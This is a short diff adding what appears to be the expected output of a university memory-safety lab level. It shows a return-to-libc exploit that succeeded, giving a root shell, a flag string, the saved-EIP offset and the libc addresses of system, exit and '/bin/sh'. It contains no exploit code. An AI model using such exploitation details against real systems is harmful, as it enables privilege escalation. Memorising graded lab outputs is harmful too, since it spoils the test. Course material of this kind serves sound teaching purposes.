@@ -1,0 +1,8 @@
+data> uid=0(root) gid=0(root) groups=0(root)
+flag{cs161-memory-safety-pwned}
+RET2LIBC_OK
+[*] saved-EIP offset = 76 bytes
+[*] system @ 0xf7dcf8e0  exit @ 0xf7dbe5b0  '/bin/sh' @ 0xf7f3cde8
+
+[PASS] Level 4: system("/bin/sh") via return-to-libc
+exit_status=0
